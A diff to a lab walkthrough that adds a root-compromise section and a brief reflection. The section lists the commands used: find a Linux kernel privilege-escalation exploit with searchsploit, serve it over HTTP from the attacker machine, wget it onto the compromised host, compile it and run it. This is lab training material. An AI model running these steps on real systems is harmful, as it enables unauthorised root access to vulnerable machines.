@@ -140,10 +140,42 @@ Hardening -> SSH Client
 
 wow that was easy and we can ssh in!
 
+## Part 6 - Root Compromise
+
+`searchsploit Linuz Kernel 2.6 `
+
+* file path 40839 which showed that it was an exploit for privilege escalation
+
+`sudo searchsploit -m 40839`
+
+<img width="673" height="177" alt="image" src="https://github.com/user-attachments/assets/b9225f53-99d1-4b70-a713-b429c5a838cc" />
+
+* start http server on host machine
+
+`python -m http.server 1234`
+
+* on ssh/cupcake connect to server and pull file
+
+`wget http://10.0.17.31:1234/40839.c`
+
+<img width="551" height="166" alt="image" src="https://github.com/user-attachments/assets/275c9228-fbd1-49d6-a612-0f78d25e4c55" />
+
+* get the script ready to run
+
+`gcc 40839.c -o meow -lpthread -lcrypt`
+
+* execute
+
+`./meow`
+
+<img width="612" height="278" alt="image" src="https://github.com/user-attachments/assets/773ef6c0-45f8-4fbb-b1e6-db5e845d2987" />
+
+* FART FIRE
+
+<img width="347" height="123" alt="image" src="https://github.com/user-attachments/assets/edef28eb-f0b1-4dd2-83ac-cd6ee47a4488" />
 
 
+## Reflection:
 
-
-
-
+This lab did through some headaches my way. It didn't help there was another script that was one digit away, 40389 that I kept trying to grab instead. I should have noticed it was a php file. 
 
